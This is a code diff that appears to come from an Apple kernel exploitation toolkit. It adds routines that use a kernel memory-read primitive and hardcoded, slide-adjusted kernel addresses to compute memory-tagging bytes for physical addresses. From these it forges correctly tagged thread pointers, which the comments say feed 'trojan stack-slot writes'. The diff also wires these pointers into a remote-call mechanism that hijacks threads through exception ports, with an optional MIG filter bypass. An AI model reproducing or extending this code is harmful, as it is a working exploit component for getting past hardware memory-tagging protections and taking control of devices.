@@ -4764,6 +4764,108 @@ uint64_t rc_thread_read64(uint64_t threadVA, uint64_t off) {
     return rc_read64_via_pa(threadVA, off, &v) ? v : 0;
 }
 
+// Tag-window byte for a PA (#161): winVA = (G0<<14) + ((pa>>18)<<14)
+// + ((pa>>4)&0x3fff) in offset form; the static region table (24B
+// entries at [fe0007f152e0], count u32*[[fe0007f152d8]]) maps winVA to
+// the aperture tag VA. The byte is read via PA aperture -- never by
+// presenting the tag VA to the carrier (pv/dim3 forms panicked
+// #150/#151). Addressing lifted from the #146-#151 probes.
+static uint64_t g_rc_tagwin_G0 = 0;
+static uint64_t g_rc_tagwin_va[64], g_rc_tagwin_pv[64], g_rc_tagwin_pg[64];
+static int g_rc_tagwin_n = -1;  // -1 unloaded, 0 failed, >0 entries loaded
+static bool rc_tag_byte_for_pa(uint64_t pa, uint8_t *byteOut) {
+    if (!byteOut) return false;
+    if (g_rc_tagwin_n < 0) {
+        g_rc_tagwin_n = 0;
+        uint64_t sl = g_kernel_slide;
+        if (!sl) return false;
+        uint64_t G0 = kread64(0xfffffe0007e98000ULL + sl) & 0xffffffffULL;
+        uint64_t cntPtr = kread64(0xfffffe0007f152d8ULL + sl);
+        uint64_t rgCnt = cntPtr ? (kread64(cntPtr) & 0xffffffffULL) : 0;
+        uint64_t rgBase = kread64(0xfffffe0007f152e0ULL + sl);
+        if (!G0 || !rgBase || (rgBase >> 48) != 0xffffULL || rgCnt == 0 || rgCnt > 64) return false;
+        int n = (int)rgCnt;
+        for (int j = 0; j < n; j++) {
+            uint64_t e = rgBase + (uint64_t)j * 24ULL;
+            g_rc_tagwin_va[j] = kread64(e);
+            g_rc_tagwin_pv[j] = kread64(e + 8);
+            g_rc_tagwin_pg[j] = kread64(e + 0x10) & 0xffffffffULL;
+        }
+        g_rc_tagwin_G0 = G0;
+        g_rc_tagwin_n = n;
+    }
+    if (g_rc_tagwin_n <= 0) return false;
+    uint64_t winVA = (g_rc_tagwin_G0 << 14) + ((pa >> 18) << 14) + ((pa >> 4) & 0x3fffULL);
+    uint64_t tagVA = 0;
+    for (int j = 0; j < g_rc_tagwin_n; j++) {
+        if (g_rc_tagwin_pv[j] && winVA >= g_rc_tagwin_va[j] &&
+            (winVA - g_rc_tagwin_va[j]) < (g_rc_tagwin_pg[j] << 14)) {
+            tagVA = g_rc_tagwin_pv[j] + (winVA - g_rc_tagwin_va[j]);
+            break;
+        }
+    }
+    if (!tagVA) return false;
+    uint64_t q = 0;
+    if (!rc_read64_via_pa(tagVA & ~7ULL, 0, &q)) return false;
+    *byteOut = (uint8_t)((q >> (8 * (tagVA & 7ULL))) & 0xffULL);
+    return true;
+}
+
+// Per-boot gate for computed tro presentation (#161): only enabled
+// after rc_tro_tag_selfvalidate cross-checks the tag-window
+// addressing against a known-good granule on this boot.
+static bool g_rc_tro_tag_validated = false;
+
+// Exported (#161): kernel-form tro pointer (canon | granule tag from
+// the tag window). Returns 0 until self-validation passes, and 0 on
+// any implausible byte -- tro pointer values feed trojan stack-slot
+// writes, so a wrong tag here is a kernel fault, never a guess.
+uint64_t rc_tro_presented_from_raw(uint64_t troRaw) {
+    if (!g_rc_tro_tag_validated) return 0;
+    uint64_t canon = rc_canonical_from_raw44(troRaw);
+    if (!canon) return 0;
+    uint64_t pa = 0;
+    if (!rc_pa_for_canon(canon, &pa)) return 0;
+    uint8_t b = 0;
+    if (!rc_tag_byte_for_pa(pa, &b)) return 0;
+    if (b == 0xff) return canon;  // granule untagged: canonical is correct
+    if (b >= 0xf1 && b <= 0xfe)
+        return (canon & ~0x0f00000000000000ULL) | ((uint64_t)(b & 0xfULL) << 56);
+    return 0;
+}
+
+// Cross-check tag-window addressing against selfTask's head thread
+// element (stored tag == granule tag on every observed boot): exact
+// nibble match on a strict-shape stored pointer enables computed tro
+// presentation for this boot; anything else leaves it fail-closed.
+static void rc_tro_tag_selfvalidate(uint64_t selfTask) {
+    uint64_t headRaw = 0;
+    if (!selfTask || !rc_read64_via_pa(selfTask, off_task_threads_next, &headRaw) || !headRaw) {
+        printf("[td] tro-tag selfvalidate: head unreadable \u2014 presentation stays 0\n");
+        fflush(stdout);
+        return;
+    }
+    uint8_t top = (uint8_t)(headRaw >> 56);
+    bool strictShape = ((top & 0xf0) == 0xf0) && top != 0xff &&
+                       (((headRaw >> 48) & 0xffULL) == 0xffULL);
+    uint64_t canon = rc_canonical_from_raw44(headRaw);
+    uint64_t pa = 0;
+    uint8_t b = 0;
+    if (!strictShape || !canon || !rc_pa_for_canon(canon, &pa) || !rc_tag_byte_for_pa(pa, &b)) {
+        printf("[td] tro-tag selfvalidate: head=%llx strict=%d \u2014 presentation stays 0\n",
+               (unsigned long long)headRaw, (int)strictShape);
+        fflush(stdout);
+        return;
+    }
+    uint8_t stored = (uint8_t)((headRaw >> 56) & 0xfULL);
+    uint8_t computed = (b == 0xff) ? 0xf : (b >= 0xf1 && b <= 0xfe) ? (uint8_t)(b & 0xf) : 0xff;
+    g_rc_tro_tag_validated = (computed == stored);
+    printf("[td] tro-tag selfvalidate: head=%llx stored=%u byte=%02x computed=%u %s\n",
+           (unsigned long long)headRaw, stored, b, computed,
+           g_rc_tro_tag_validated ? "VALIDATED" : "MISMATCH \u2014 presentation stays 0");
+    fflush(stdout);
+}
+
 static bool rc_irg_tag_at(int form, int rule, uint64_t canonVA, uint64_t elemPA,
                           uint32_t elemsize, uint32_t hdr, uint32_t epp,
                           uint8_t *tagOut) {
@@ -6649,6 +6751,15 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
             }
         }
     }
+    if (troOk) {
+        // #161: validate tag-window addressing on this boot, then take
+        // the kernel-form tro pointer value (0 until validated).
+        rc_tro_tag_selfvalidate(selfTask);
+        dummyThreadTro = rc_tro_presented_from_raw(dummyTroRaw);
+        printf("[td] dummy tro presented=%llx raw=%llx\n",
+               (unsigned long long)dummyThreadTro, (unsigned long long)dummyTroRaw);
+        fflush(stdout);
+    }
     if (troOk)
     RC_DEBUG("[%s:%d] dummyThreadTro=%#llx\n",
              __FUNCTION__, __LINE__, dummyThreadTro);
@@ -7617,7 +7728,7 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
         pthread_create_suspended_np(&dummyThread, NULL, (void *(*)(void *))dummyFunc, NULL);
         g_RC_dummyThreadMach = pthread_mach_thread_np(dummyThread);
         g_RC_dummyThreadAddr = task_get_ipc_port_kobject(selfTask, g_RC_dummyThreadMach);
-        g_RC_dummyThreadTro  = rc_tro_tagged_from_raw(rc_thread_read64(g_RC_dummyThreadAddr, off_thread_t_tro));  // #160 PA read
+        g_RC_dummyThreadTro  = rc_tro_presented_from_raw(rc_thread_read64(g_RC_dummyThreadAddr, off_thread_t_tro));  // #161 tag-window form (0 until validated)
         sleep(1);
         if (!set_exception_port_on_thread(secondExceptionPort, g_RC_callThreadAddr, useMigFilterBypass)) {
             if(useMigFilterBypass)
